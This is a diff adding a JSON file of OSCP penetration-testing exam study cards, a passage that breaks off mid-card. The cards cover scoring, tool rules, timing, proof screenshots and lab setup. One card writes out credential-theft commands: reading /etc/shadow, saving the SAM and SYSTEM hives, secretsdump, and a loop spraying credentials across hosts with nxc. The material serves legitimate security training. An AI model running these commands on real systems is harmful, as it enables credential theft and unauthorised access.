@@ -1,0 +1,1755 @@
+[
+ {
+  "id": "v3-exam-0",
+  "phase": "Exam Rules & Strategy",
+  "title": "OSCP Exam Scoring",
+  "description": "3 standalone machines (20 pts each = 60) + 1 AD set (10+10+20 = 40) = 100 total. Pass mark: 70 points. Bonus points: 10 from lab report (if eligible). Partial AD credit is now available — you do NOT need to own the full chain.",
+  "commands": [
+   {
+    "cmd": "Standalone: 10 pts initial access + 10 pts privesc = 20 pts each",
+    "explanation": "Standalone split: the foothold and the escalation are worth the same, so a half-owned machine is worth as much as half a new one"
+   },
+   {
+    "cmd": "AD set: Machine 1 = 10 pts, Machine 2 = 10 pts, DC = 20 pts",
+    "explanation": "AD set is scored per machine, so an incomplete chain still earns points and still needs its own proof evidence"
+   },
+   {
+    "cmd": "Common pass: full AD (40) + 2 full standalones (40) = 80 pts",
+    "explanation": "A common safe route to a pass, with a margin above the pass mark rather than exactly on it"
+   }
+  ],
+  "links": [
+   {
+    "label": "OffSec Exam Guide",
+    "url": "https://help.offsec.com/hc/en-us/articles/360040165632-OSCP-Exam-Guide"
+   },
+   {
+    "label": "OSCP Exam Overview",
+    "url": "https://www.offsec.com/courses/pen-200/"
+   }
+  ],
+  "tools": [
+   {
+    "label": "OffSec OSCP exam guide",
+    "url": "https://help.offsec.com/hc/en-us/articles/360040165632-OSCP-Exam-Guide"
+   }
+  ],
+  "guides": [
+   {
+    "label": "7 Real OSCP Exam Tips From An OSCP",
+    "url": "https://assume-breach.medium.com/7-real-oscp-exam-tips-from-an-oscp-9d82ab18f0fa"
+   },
+   {
+    "label": "OSCP Study Tips (OffSec)",
+    "url": "https://www.offsec.com/blog/oscp-study-tips-to-help-you-succeed/"
+   }
+  ],
+  "kind": "reference",
+  "objective": "Know exactly where the points are, so you can tell at any hour of the exam which remaining work is worth the most and whether you are already over the line.",
+  "env": "either",
+  "interpretation": "Work backwards from seventy. The useful consequence of the split is that two half-machines are worth the same as one whole machine, so when you hold a foothold on two standalones and root on neither, escalating either is worth as much as owning a third box from scratch. The AD set is scored per machine, which means an incomplete chain is still worth points and is worth documenting properly rather than abandoning. Nothing is credited without evidence, so count a machine as scored only when the proof screenshot exists and shows the flag together with whoami, hostname and the host's IP. Two things to verify rather than trust here: whether bonus points apply to your enrolment at all and what currently earns them, and the exact point split for your exam version. Both are published in the official exam guide and in your exam control panel, and both have changed before - check them before exam day rather than planning around this card."
+ },
+ {
+  "id": "v3-exam-1",
+  "phase": "Exam Rules & Strategy",
+  "title": "Tool Restrictions — READ THIS",
+  "description": "BANNED: SQLmap, auto-exploitation tools (sqlninja, db_autopwn, browser_autopwn, AutoSploit, commercial tools). RESTRICTED: Metasploit Framework & Meterpreter — allowed on ONE machine only (choose wisely). Allowed: Nmap NSE, Nikto, Burp Community/Pro, manual exploitation, custom scripts.",
+  "commands": [
+   {
+    "cmd": "Allowed: nmap (all features), Nikto, Burp Suite, gobuster, feroxbuster, wpscan, hydra, hashcat, john, impacket, bloodhound, nxc, evil-winrm, chisel, ligolo-ng, custom scripts",
+    "explanation": "The tools you can use freely on every target. Treat 'nmap, all features' with care: confirm against the guide before running exploit-category NSE scripts rather than enumeration ones"
+   },
+   {
+    "cmd": "BANNED: sqlmap, sqlninja, db_autopwn, browser_autopwn, AutoSploit, any commercial auto-exploit tool",
+    "explanation": "Automated and commercial exploitation tooling is not permitted against exam targets. At minimum you forfeit that target, and it can be treated as a rules violation - do not test the boundary"
+   },
+   {
+    "cmd": "RESTRICTED: msfconsole, meterpreter, msfvenom payloads caught by multi/handler — ALL count as Metasploit use on that ONE machine",
+    "explanation": "Metasploit and Meterpreter are limited to ONE target of your choosing. This card counts multi/handler as using that allowance, which is the conservative reading - verify the current guide wording before relying on anything looser"
+   }
+  ],
+  "links": [
+   {
+    "label": "OffSec Exam Guide – Restrictions",
+    "url": "https://help.offsec.com/hc/en-us/articles/360040165632-OSCP-Exam-Guide"
+   },
+   {
+    "label": "Allowed & Banned Tools Discussion",
+    "url": "https://www.reddit.com/r/oscp/comments/13uyp67/oscp_allowed_tools_2023/"
+   }
+  ],
+  "tools": [
+   {
+    "label": "OffSec OSCP exam guide",
+    "url": "https://help.offsec.com/hc/en-us/articles/360040165632-OSCP-Exam-Guide"
+   },
+   {
+    "label": "Metasploit Framework",
+    "url": "https://github.com/rapid7/metasploit-framework"
+   }
+  ],
+  "guides": [
+   {
+    "label": "Conquering the OSCP - Exam Tricks",
+    "url": "https://www.schellman.com/blog/penetration-testing/conquering-the-oscp-self-study-tips-and-exam-tricks"
+   }
+  ],
+  "kind": "reference",
+  "objective": "Know which tools you may run against exam targets, so a tool choice never costs you points on a machine you have already solved.",
+  "env": "either",
+  "interpretation": "The core of the official policy is narrow and stable: commercial exploitation tools and automated exploitation frameworks are not permitted against exam targets, and Metasploit together with the Meterpreter payload may be used against only ONE target machine of your choosing. Everything else on this card is an interpretation of that, and interpretations drift. Read the restricted-tools section of the current official OSCP exam guide before exam day and treat it, not this card, as the authority - if the guide and this card disagree, the guide wins. Two specifics to handle carefully. The allowed list here says nmap with all features; that is broader than I can confirm, and the exploit-oriented NSE categories sit close to the automated-exploitation line, so check the guide before running NSE scripts that exploit rather than enumerate. And this card's position that exploit/multi/handler counts as your one Metasploit use is the conservative reading: assuming it counts can only cost you convenience, while assuming it does not can cost you the exam, so default to conservative and change only on the guide's own wording. Automated SQL injection tooling is the one people reach for by reflex under time pressure - exploit injection by hand, with Burp and your own requests. If you are ever unsure about a specific tool, the question is answerable before the exam, not during it."
+ },
+ {
+  "id": "v3-exam-2",
+  "phase": "Exam Rules & Strategy",
+  "title": "Time Management",
+  "description": "23 hours 45 minutes hacking + 24 hours to write report. Suggested: 1h full recon ALL machines, then attack easiest first. If stuck >45min, rotate. Take breaks. Sleep 3-4h if needed — fresh eyes find things tired eyes miss.",
+  "commands": [
+   {
+    "cmd": "Hours 0-1: Full port scan ALL machines, note services",
+    "explanation": "Scan everything first and in parallel, so no target is idle while you work another"
+   },
+   {
+    "cmd": "Hours 1-6: AD set (use provided creds, chain through)",
+    "explanation": "Do the chained AD work while you are fresh, since it needs the most held context"
+   },
+   {
+    "cmd": "Hours 6-14: Standalones (3h each, rotate if stuck)",
+    "explanation": "Bounded slots per standalone, with a written start time so rotation happens on the clock"
+   },
+   {
+    "cmd": "Hours 14+: Revisit stuck machines, verify ALL proofs",
+    "explanation": "Reserve the end for stuck machines and for verifying every proof - unverified evidence loses points you already earned"
+   }
+  ],
+  "links": [
+   {
+    "label": "OffSec Exam Guide",
+    "url": "https://help.offsec.com/hc/en-us/articles/360040165632-OSCP-Exam-Guide"
+   },
+   {
+    "label": "Time Management Tips – TJ Null",
+    "url": "https://www.netsecfocus.com/oscp/2021/03/06/The_Journey_to_Try_Harder-_TJnull-s_Preparation_Guide_for_PEN-200_PWK_OSCP_2.0.html"
+   }
+  ],
+  "tools": [
+   {
+    "label": "OffSec OSCP exam guide",
+    "url": "https://help.offsec.com/hc/en-us/articles/360040165632-OSCP-Exam-Guide"
+   },
+   {
+    "label": "Obsidian",
+    "url": "https://obsidian.md/"
+   }
+  ],
+  "guides": [
+   {
+    "label": "7 Real OSCP Exam Tips From An OSCP",
+    "url": "https://assume-breach.medium.com/7-real-oscp-exam-tips-from-an-oscp-9d82ab18f0fa"
+   },
+   {
+    "label": "OSCP/CTF Tips and Tricks",
+    "url": "https://medium.com/@TheHuskyHacker/oscp-ctf-tips-and-tricks-835e7c2ab96a"
+   },
+   {
+    "label": "How to Perform During the OSCP Exam",
+    "url": "https://infosecwriteups.com/how-to-perform-during-the-oscp-oscp-exam-in-2024-5a40516ae3f5"
+   },
+   {
+    "label": "OSCP Study Tips (OffSec)",
+    "url": "https://www.offsec.com/blog/oscp-study-tips-to-help-you-succeed/"
+   }
+  ],
+  "kind": "reference",
+  "objective": "Have a time plan before the clock starts, so each hour is spent on the highest-value remaining work instead of on the machine you are currently annoyed by.",
+  "env": "either",
+  "interpretation": "Treat this as a budget, not a schedule. The parts that matter are the shape: scan everything first so no machine sits idle while you work another, do the chained AD work while your thinking is sharpest, give each standalone a bounded slot, and reserve the last hours for revisiting stuck machines and verifying proofs. The verification reserve is not optional - finishing the hacking window with an unverified proof screenshot is how owned machines go uncredited. Rotation needs a written start time per machine, because the felt sense of 'nearly there' is unreliable at hour ten. Two cautions. The AD block assumes you are given starting credentials, which depends on your exam's scenario - read the exam brief rather than this card. And the hour figures are suggestions; the only fixed numbers are the hacking window and the separate reporting window, which you should confirm in the official exam guide and your control panel."
+ },
+ {
+  "id": "v3-exam-3",
+  "phase": "Exam Rules & Strategy",
+  "title": "Proof & Screenshot Requirements",
+  "description": "For EVERY machine: capture proof.txt (or local.txt for low-priv), show it with whoami + hostname + IP in the SAME screenshot. Screenshots MUST show the interactive shell — no blind command output. No screenshot = no points.",
+  "commands": [
+   {
+    "cmd": "cat /root/proof.txt && whoami && hostname && ip addr",
+    "explanation": "Linux root proof: flag, user, hostname and interface addresses in one frame"
+   },
+   {
+    "cmd": "type C:\\Users\\Administrator\\Desktop\\proof.txt & whoami & hostname & ipconfig",
+    "explanation": "Windows administrator proof: the same four elements chained so they land in one screenshot"
+   }
+  ],
+  "links": [
+   {
+    "label": "OffSec Proof Requirements",
+    "url": "https://help.offsec.com/hc/en-us/articles/360040165632-OSCP-Exam-Guide"
+   },
+   {
+    "label": "Proof Collection Guide",
+    "url": "https://book.hacktricks.wiki/en/generic-methodologies-and-resources/pentesting-methodology.html"
+   }
+  ],
+  "tools": [
+   {
+    "label": "Flameshot",
+    "url": "https://github.com/flameshot-org/flameshot"
+   },
+   {
+    "label": "OSCP report template (noraj)",
+    "url": "https://github.com/noraj/OSCP-Exam-Report-Template-Markdown"
+   }
+  ],
+  "guides": [
+   {
+    "label": "Importance of Report Writing",
+    "url": "https://offsec.com/blog/importance-of-report-writing-for-pen-testers"
+   }
+  ],
+  "kind": "reference",
+  "objective": "Know exactly what a proof screenshot must contain before you take it, because evidence that is incomplete cannot be fixed after the machine is reverted.",
+  "env": "either",
+  "interpretation": "The requirement is one screenshot that shows four things together: the flag contents, whoami, the hostname, and the host's own IP address, taken in an interactive shell on the target. Chaining them into a single command line is the simple way to guarantee they are in one frame. Read 'the host's IP' literally - it must be the target's address as seen from the target, which is why ip addr or ipconfig is in the command rather than your notes. The failure modes are mundane and expensive. A screenshot of blind or semi-interactive command output, for instance a web shell printing text into a browser, does not show an interactive shell; get a proper shell before capturing. Copying the flag text into your notes instead of photographing the terminal leaves you with a string and no evidence. And a revert changes the flag, so a screenshot taken before a revert no longer matches a flag you quote afterwards - recapture rather than reusing. On the low-privilege commands here, note that the Linux one does not print an IP, so add ip addr before you screenshot it, and that cmd.exe will not reliably expand a wildcard in the directory part of a path, so substitute the real username if it errors. Confirm the current evidence requirements in the official exam guide; where this card and the guide differ, the guide decides.",
+  "alternatives": [
+   {
+    "cmd": "cat /home/*/local.txt && whoami && hostname",
+    "explanation": "Low-privilege flag on Linux - worth capturing before you attempt escalation, since escalation can break the box",
+    "note": "Prints no IP address. Add ip addr before screenshotting, or the shot is missing a required element."
+   },
+   {
+    "cmd": "type C:\\Users\\*\\Desktop\\local.txt & whoami & hostname",
+    "explanation": "Low-privilege flag on Windows",
+    "note": "Prints no IP address, so add ipconfig. cmd.exe will not reliably expand a wildcard in the directory part of the path - substitute the real username if it errors."
+   }
+  ],
+  "seeAlso": [
+   {
+    "id": "v3-sa-43",
+    "title": "Capture proof flags",
+    "why": "the commands that actually capture the proof"
+   }
+  ]
+ },
+ {
+  "id": "v3-exam-4",
+  "phase": "Exam Rules & Strategy",
+  "title": "VPN & Workspace Setup",
+  "description": "Connect to the exam VPN. Create per-machine directories. Start terminal logging immediately — your report depends on it.",
+  "commands": [
+   {
+    "cmd": "sudo openvpn exam.ovpn",
+    "explanation": "Bring up the exam VPN. Leave it in its own terminal; it stays in the foreground"
+   },
+   {
+    "cmd": "ip addr show tun0",
+    "explanation": "Read your own attacking address off tun0. This is the ATTACKER_IP every payload and listener needs"
+   },
+   {
+    "cmd": "mkdir -p oscp-exam/{standalone{1,2,3},ad-set}/{scans,exploits,loot,screenshots}",
+    "explanation": "Create the per-machine evidence tree before the first scan, so scans, loot and screenshots file themselves"
+   },
+   {
+    "cmd": "script -a oscp-exam/terminal-$(date +%H%M).log",
+    "explanation": "Start full terminal logging. Everything after this point is captured for the report at no effort"
+   }
+  ],
+  "links": [
+   {
+    "label": "OffSec VPN Guide",
+    "url": "https://help.offsec.com/hc/en-us/articles/360040582872-How-to-connect-to-the-VPN-Labs"
+   },
+   {
+    "label": "OSCP Lab Setup",
+    "url": "https://www.netsecfocus.com/oscp/2021/03/06/The_Journey_to_Try_Harder-_TJnull-s_Preparation_Guide_for_PEN-200_PWK_OSCP_2.0.html"
+   }
+  ],
+  "tools": [
+   {
+    "label": "Kali Linux",
+    "url": "https://www.kali.org/get-kali/"
+   },
+   {
+    "label": "Obsidian",
+    "url": "https://obsidian.md/"
+   },
+   {
+    "label": "CherryTree",
+    "url": "https://github.com/giuspen/cherrytree"
+   }
+  ],
+  "guides": [
+   {
+    "label": "OSCP Study Tips (OffSec)",
+    "url": "https://www.offsec.com/blog/oscp-study-tips-to-help-you-succeed/"
+   }
+  ],
+  "kind": "check",
+  "objective": "Confirm before you touch a target that the VPN is up, you know your own attacking address, and every command you run from now on is being logged into a per-machine evidence tree.",
+  "env": "kali",
+  "prereqs": [
+   {
+    "text": "The exam VPN pack downloaded from your exam control panel, and the target list it gives you"
+   },
+   {
+    "text": "Do this once at the start of the exam, before the first scan - retrofitting evidence directories and logging later does not work"
+   }
+  ],
+  "expected": "openvpn ends with a line stating that the initialization sequence is complete and then stays running. ip addr show tun0 prints a tun0 interface with an inet address on the exam VPN range. The mkdir produces the directory tree silently. script prints that it has started and then returns a new prompt inside the logged session.",
+  "interpretation": "Two things here are the ones you will regret skipping. The tun0 address is your ATTACKER_IP for every reverse shell and every hosted payload all exam, so read it off the interface rather than from memory, and re-read it if the VPN ever reconnects, because a stale address in a payload produces a shell that never arrives and looks exactly like a failed exploit. And logging only captures what happens after you start it, so start it before the first scan. Note that openvpn stays in the foreground: leave it its own terminal rather than backgrounding it and losing the log of why it dropped. If tun0 exists but every target is unreachable, that is not automatically your problem - exam machines may not have started yet, or may need starting from the control panel, so check there before rescanning. The brace expansion in the mkdir is bash syntax; it will not do what you expect in a shell that does not support it, so check the tree was actually created rather than assuming.",
+  "decision": [
+   {
+    "set": "done",
+    "when": "tun0 is up with an address you have written down, the evidence tree exists, and terminal logging is running"
+   },
+   {
+    "set": "review",
+    "when": "tun0 is up but no target answers - check the exam control panel for machines that are not started before you blame the VPN"
+   },
+   {
+    "set": "blocked",
+    "when": "No tun0 after the VPN connects, or openvpn exits with an error - nothing else will work until this does"
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "tmux new -s exam",
+    "explanation": "A session that survives a disconnect, with a pane per machine",
+    "note": "Pick one order and keep to it: script inside tmux, or tmux inside script. Nesting them the other way fills the log with redraw noise."
+   },
+   {
+    "cmd": "echo 'Target 1: $IP1 | Target 2: $IP2 | Target 3: $IP3 | AD: $IP4-$IP6' > oscp-exam/targets.txt",
+    "explanation": "Record the target addresses in one file the moment you are given them",
+    "note": "$IP1 through $IP6 are not substitution tokens - type the real addresses in."
+   }
+  ]
+ },
+ {
+  "id": "v3-sa-43",
+  "phase": "Reference: Proof & Loot",
+  "title": "Capture proof flags",
+  "description": "local.txt = low-priv proof. proof.txt = root/admin proof. ALWAYS capture with whoami + hostname + IP in one screenshot. No screenshot = no points.",
+  "commands": [
+   {
+    "cmd": "cat /root/proof.txt && whoami && hostname && ip addr show",
+    "explanation": "Linux root proof: flag, user, hostname and addresses in one frame, in one interactive shell"
+   },
+   {
+    "cmd": "type C:\\Users\\Administrator\\Desktop\\proof.txt & whoami & hostname & ipconfig",
+    "explanation": "Windows administrator proof: the same four elements chained so nothing is in a separate screenshot"
+   }
+  ],
+  "links": [
+   {
+    "label": "OffSec Proof Guide",
+    "url": "https://help.offsec.com/hc/en-us/articles/360040165632-OSCP-Exam-Guide"
+   }
+  ],
+  "tools": [
+   {
+    "label": "Flameshot",
+    "url": "https://github.com/flameshot-org/flameshot"
+   },
+   {
+    "label": "OSCP report template (noraj)",
+    "url": "https://github.com/noraj/OSCP-Exam-Report-Template-Markdown"
+   }
+  ],
+  "guides": [
+   {
+    "label": "Importance of Report Writing",
+    "url": "https://offsec.com/blog/importance-of-report-writing-for-pen-testers"
+   }
+  ],
+  "kind": "check",
+  "objective": "Convert the access you have into evidence that will be credited - the flag plus proof of who and where you are, in one interactive shell, before anything can revert.",
+  "env": "either",
+  "prereqs": [
+   {
+    "text": "A shell on the target",
+    "need": "shell"
+   },
+   {
+    "text": "For proof.txt, elevated access. local.txt is readable at user level and is worth capturing before you attempt escalation",
+    "need": "root"
+   }
+  ],
+  "expected": "The flag prints as a single line of hex-like text, followed by your username, the host's own hostname, and its interface addresses, all in the same terminal output and the same session. On a Linux host that is a shell prompt you typed into; on Windows the & chain prints each result in turn.",
+  "interpretation": "The evidence is the screenshot, not the flag text, and the screenshot has to show four things together: flag contents, whoami, hostname, and the target's own IP address as seen from the target. That is why the address command is in the chain rather than copied from your notes. The expensive failure modes are all mundane. A capture taken through a blind or semi-interactive channel - a web shell printing into a browser, or a command whose output you are reading out of a file - does not show an interactive shell; get a proper shell first. Transcribing the flag into your notes and photographing nothing leaves you with a string you cannot prove. A revert changes the flag, so evidence taken before a revert will contradict a flag quoted after one: recapture rather than reusing. Capture local.txt while you are still the low-privileged user, because escalation attempts break machines and the foothold half of the points is already earned. Note that the Windows chain uses & rather than &&, so each command runs even if the one before it failed - read every line of the output rather than assuming the flag at the top is real. If you can see the file but not read it, that is an access problem to solve, not evidence to submit.",
+  "decision": [
+   {
+    "set": "done_find",
+    "when": "Flag captured in a screenshot that shows the flag, whoami, hostname and the target's IP together in an interactive shell - filed into that machine's evidence directory"
+   },
+   {
+    "set": "done",
+    "when": "local.txt captured and evidenced; escalation still outstanding, so the machine is half scored"
+   },
+   {
+    "set": "review",
+    "when": "Flag read but the evidence is incomplete - missing an element, or not an interactive shell - recapture now, before anything reverts"
+   },
+   {
+    "set": "blocked",
+    "when": "Flag file not found or not readable at this privilege level - this is an access problem, go back to escalation"
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "cat /home/*/local.txt && whoami && hostname",
+    "explanation": "Linux low-privilege flag. Capture this before attempting escalation, since escalation can break the box",
+    "note": "Prints no IP address - add ip addr show before screenshotting, or the shot is incomplete."
+   },
+   {
+    "cmd": "type C:\\Users\\*\\Desktop\\local.txt & whoami & hostname",
+    "explanation": "Windows low-privilege flag",
+    "note": "Prints no IP address, so add ipconfig. cmd.exe will not reliably expand a wildcard in the directory part of the path - substitute the real username if it errors."
+   },
+   {
+    "cmd": "find / -name proof.txt -o -name local.txt 2>/dev/null",
+    "explanation": "Linux: locate the flag files when they are not where you expected"
+   },
+   {
+    "cmd": "dir /s /b C:\\proof.txt C:\\local.txt 2>nul",
+    "explanation": "Windows: locate the flag files when they are not on a desktop",
+    "note": "cmd.exe syntax, and these two paths only. Use dir /s /b C:\\*proof.txt to search the whole drive."
+   },
+   {
+    "cmd": "echo '========================================' && echo 'PROOF CAPTURE - SCREENSHOT THIS' && echo '========================================' && (cat /root/proof.txt 2>/dev/null || type C:\\Users\\Administrator\\Desktop\\proof.txt 2>nul) && echo '---' && whoami && hostname && (ip addr show tun0 2>/dev/null || ipconfig 2>nul) && echo '========================================'",
+    "explanation": "One formatted capture with visible borders that tries both platforms, so a single screenshot is unambiguous",
+    "note": "The 2>/dev/null and 2>nul redirections and the || fallbacks hide failures: an empty flag section means the file was not readable, not that the command worked."
+   }
+  ],
+  "seeAlso": [
+   {
+    "id": "v3-exam-3",
+    "title": "Proof & Screenshot Requirements",
+    "why": "what the exam guide requires a proof screenshot to show"
+   }
+  ]
+ },
+ {
+  "id": "v3-sa-44",
+  "phase": "Reference: Proof & Loot",
+  "title": "Harvest credentials for reuse",
+  "description": "After rooting a standalone, harvest ALL credentials. They might work on other exam machines. Check databases, configs, history, and hashes.",
+  "commands": [
+   {
+    "cmd": "cat /etc/shadow",
+    "explanation": "Linux: the local password hashes, readable only as root"
+   },
+   {
+    "cmd": "reg save HKLM\\SAM sam.bak && reg save HKLM\\SYSTEM system.bak",
+    "explanation": "Windows: dump the registry hives that hold the local account hashes",
+    "note": "Needs administrator. The .bak files are written on the TARGET - you still have to transfer them to Kali."
+   },
+   {
+    "cmd": "impacket-secretsdump -sam sam.bak -system system.bak LOCAL",
+    "explanation": "Extract the NTLM hashes from the dumped hives on your own machine"
+   }
+  ],
+  "links": [
+   {
+    "label": "OffSec Proof Guide",
+    "url": "https://help.offsec.com/hc/en-us/articles/360040165632-OSCP-Exam-Guide"
+   }
+  ],
+  "tools": [
+   {
+    "label": "LaZagne",
+    "url": "https://github.com/AlessandroZ/LaZagne"
+   },
+   {
+    "label": "PEASS-ng (LinPEAS/WinPEAS)",
+    "url": "https://github.com/peass-ng/PEASS-ng"
+   },
+   {
+    "label": "NetExec",
+    "url": "https://github.com/Pennyw0rth/NetExec"
+   }
+  ],
+  "kind": "check",
+  "objective": "Find out which credentials and hashes this machine is holding, and whether any of them open a host you have not got into yet.",
+  "env": "either",
+  "prereqs": [
+   {
+    "text": "A shell on the target",
+    "need": "shell"
+   },
+   {
+    "text": "Elevated access - the hash stores and most config locations are unreadable without it",
+    "need": "root"
+   }
+  ],
+  "expected": "/etc/shadow prints one line per account with the hash field between colons, typically starting $6$ for SHA-512; accounts with * or ! have no usable hash. reg save prints that the operation completed successfully and writes the two .bak files on the target. secretsdump prints lines in the form user:rid:lmhash:nthash::: for each local account.",
+  "interpretation": "The point of this card is not the hashes, it is the reuse. Credentials found here are most valuable on a host you have not compromised, so file every one into your notes with where it came from, and test it against other in-scope hosts and protocols rather than only the machine it was found on. Read the results carefully. An NT hash of 31d6cfe0d16ae931b73c59d7e0c089c0 is the hash of an empty password, so it is not a crackable finding. Local account hashes can be passed rather than cracked, while cached domain credentials recovered from an LSA dump cannot be passed and crack very slowly, so do not sink exam hours into them. /etc/shadow being unreadable is a privilege answer and a complete result at this level, not a failure of the check. Two mechanical traps: the registry hives are written on the target, so a successful reg save still leaves you with nothing until you transfer the files, and the search commands here cover one file or one directory each, so an empty result means that location was clean rather than that the machine holds no credentials. On the spraying step, scope and lockout are the real risks - read the password policy before spraying a domain, and keep the host list inside the exam's own targets.",
+  "decision": [
+   {
+    "set": "done_find",
+    "when": "Credentials or hashes recovered - record each with its source and test it against the other in-scope hosts and protocols"
+   },
+   {
+    "set": "done_none",
+    "when": "The hash stores and config locations were readable and held nothing new - a complete result, move on"
+   },
+   {
+    "set": "review",
+    "when": "Some sources were unreadable, or hives were dumped but never transferred and extracted - those are untested, not clean"
+   },
+   {
+    "set": "blocked",
+    "when": "No elevated access yet, so the hash stores are out of reach - escalate first and come back"
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "cat /home/*/.bash_history 2>/dev/null",
+    "explanation": "Every user's shell history, which regularly contains a password typed on a command line"
+   },
+   {
+    "cmd": "findstr /si 'password' C:\\inetpub\\wwwroot\\web.config 2>nul",
+    "explanation": "IIS application configuration, a standard home for database and service credentials",
+    "note": "cmd.exe syntax, and this one file only. Widen to the whole webroot if it comes back empty."
+   },
+   {
+    "cmd": "cat /var/www/html/*.php 2>/dev/null | grep -iE 'password|passwd|pwd|db_pass'",
+    "explanation": "Web application configuration on Linux, searched for the usual credential variable names"
+   },
+   {
+    "cmd": "echo 'Testing found creds across all exam machines:'; for ip in $IP1 $IP2 $IP3 $AD1 $AD2 $DC; do echo \"=== $ip ===\"; nxc smb $ip -u 'founduser' -p 'foundpass' 2>/dev/null; nxc winrm $ip -u 'founduser' -p 'foundpass' 2>/dev/null; nxc ssh $ip -u 'founduser' -p 'foundpass' 2>/dev/null; done",
+    "explanation": "Spray what you found across the other exam machines and protocols in one pass",
+    "note": "$IP1, $IP2, $AD1 and the rest are NOT substitution tokens - type the real addresses in. This reaches hosts other than the target, so keep it strictly inside your exam scope and check the lockout policy first."
+   }
+  ]
+ },
+ {
+  "id": "v3-sa-45",
+  "phase": "Reference: Proof & Loot",
+  "title": "Post-exploitation network enumeration",
+  "description": "After rooting a standalone, enumerate networks and connections. You may discover routes or credentials useful for other exam machines.",
+  "commands": [
+   {
+    "cmd": "ip addr && ip route && arp -a",
+    "explanation": "Linux: interfaces, routing table and ARP cache in one pass"
+   },
+   {
+    "cmd": "ipconfig /all && route print && arp -a",
+    "explanation": "Windows: the same three views"
+   },
+   {
+    "cmd": "ss -tulnp || netstat -tulnp",
+    "explanation": "Linux: what is listening and what is already connected, with the owning process where you have the rights"
+   }
+  ],
+  "links": [
+   {
+    "label": "OffSec Proof Guide",
+    "url": "https://help.offsec.com/hc/en-us/articles/360040165632-OSCP-Exam-Guide"
+   }
+  ],
+  "tools": [
+   {
+    "label": "NetExec",
+    "url": "https://github.com/Pennyw0rth/NetExec"
+   },
+   {
+    "label": "chisel",
+    "url": "https://github.com/jpillora/chisel"
+   },
+   {
+    "label": "Ligolo-ng",
+    "url": "https://github.com/nicocha30/ligolo-ng"
+   }
+  ],
+  "kind": "check",
+  "objective": "Find out what this compromised host can see that you cannot: another network interface, a service bound only to localhost, or named hosts you have not met.",
+  "env": "either",
+  "prereqs": [
+   {
+    "text": "A shell on the target",
+    "need": "shell"
+   },
+   {
+    "text": "Elevated access helps - process ownership on listeners and some config files need it",
+    "need": "root"
+   }
+  ],
+  "expected": "One interface plus loopback on a single-homed host, or a second interface on a different range if the host is dual-homed. The listener list shows addresses as 0.0.0.0 or :: for services reachable from outside and 127.0.0.1 or ::1 for ones that are not. The ARP cache lists addresses the host has recently spoken to.",
+  "interpretation": "Two findings on this card are worth real time. A service bound only to 127.0.0.1 is one you could not have found from outside and is a classic missed route - a database, an admin interface or a management port that is only reachable from on the box, which you reach either locally or through a forward. And a second interface on a different range means this host sits between two networks. Everything else is usually context. Be careful about what you conclude from a route: on the current exam the standalone machines and the AD set are separate environments, so an extra interface or an unfamiliar range found on a standalone will usually not lead to the AD set - read your own exam brief and scope instructions rather than assuming a pivot exists, and never scan outside the addresses you were given. The ARP cache is evidence of contact, not of a live host now, and an empty one just means the host has not spoken to anyone recently. If a command is simply missing, which happens on minimal Linux targets, that is a tooling gap rather than a clean result: ss and netstat are not always both present, which is exactly why the primary command tries one and falls back.",
+  "decision": [
+   {
+    "set": "done_find",
+    "when": "A second interface, a localhost-only service, or named hosts you had not seen - follow it up, checking first that it is inside your scope"
+   },
+   {
+    "set": "done_none",
+    "when": "Single interface, nothing bound only to loopback, nothing new in the host or DNS configuration - a complete result"
+   },
+   {
+    "set": "review",
+    "when": "Commands missing on the target, or listener output with no process information for want of privilege - partially tested"
+   },
+   {
+    "set": "blocked",
+    "when": "No shell on the host, or the shell is too limited to run these - come back with a better one"
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "netstat -ano",
+    "explanation": "Windows: all connections and listeners with owning PIDs"
+   },
+   {
+    "cmd": "cat /etc/hosts && cat /etc/resolv.conf",
+    "explanation": "Linux: DNS configuration and static host entries, which often name hosts you have not seen"
+   },
+   {
+    "cmd": "find / -name '*.conf' -o -name '*.txt' -o -name '*.bak' 2>/dev/null | head -50",
+    "explanation": "Hunt for configuration files and backups left on disk",
+    "note": "Three separate -name tests without grouping parentheses, so the 2>/dev/null only applies to the last one and you will see permission noise. head -50 truncates the result."
+   }
+  ]
+ },
+ {
+  "id": "v3-ref-7a",
+  "phase": "Reference: Exam Strategy & Decision Support",
+  "title": "I'm stuck — emergency checklist",
+  "description": "If you've been stuck on a machine for 30+ minutes, run through this checklist systematically before moving on. Most people fail because they stop enumerating, not because the exploit is hard.",
+  "commands": [
+   {
+    "cmd": "Re-read ALL nmap output — did you miss a port, a version, or a script finding?",
+    "explanation": "Step 1: reread the scan output end to end - the missed port, version or script line is the most common reason a box stalls"
+   },
+   {
+    "cmd": "Check page source, robots.txt, sitemap.xml, /.git/, /.svn/, /backup/, /.DS_Store",
+    "explanation": "Step 2: the cheap hidden-content checks, each a couple of seconds, that occasionally hand you the whole box"
+   },
+   {
+    "cmd": "Try ALL found credentials on EVERY service (SSH, FTP, SMB, web, RDP, WinRM, database)",
+    "explanation": "Step 3: spray every credential you hold at every service on every in-scope host - reuse is deliberately built into these machines"
+   },
+   {
+    "cmd": "Re-run directory brute force with a DIFFERENT wordlist (big.txt, common.txt, raft-large)",
+    "explanation": "Step 4: a second directory brute force with a genuinely different wordlist, which is a new attempt rather than a repeat"
+   }
+  ],
+  "links": [
+   {
+    "label": "HackTricks – Methodology",
+    "url": "https://book.hacktricks.wiki/en/generic-methodologies-and-resources/pentesting-methodology.html"
+   },
+   {
+    "label": "TJ Null OSCP Guide",
+    "url": "https://www.netsecfocus.com/oscp/2021/03/06/The_Journey_to_Try_Harder-_TJnull-s_Preparation_Guide_for_PEN-200_PWK_OSCP_2.0.html"
+   }
+  ],
+  "tools": [
+   {
+    "label": "PEASS-ng (LinPEAS/WinPEAS)",
+    "url": "https://github.com/peass-ng/PEASS-ng"
+   },
+   {
+    "label": "GTFOBins",
+    "url": "https://gtfobins.github.io/"
+   },
+   {
+    "label": "LOLBAS",
+    "url": "https://lolbas-project.github.io/"
+   },
+   {
+    "label": "Exploit-DB / searchsploit",
+    "url": "https://gitlab.com/exploit-database/exploitdb"
+   }
+  ],
+  "guides": [
+   {
+    "label": "Useful OSCP Notes & Commands",
+    "url": "https://falconspy.medium.com/useful-oscp-notes-commands-d71b5eda7b02"
+   },
+   {
+    "label": "OSCP Cheat Sheet",
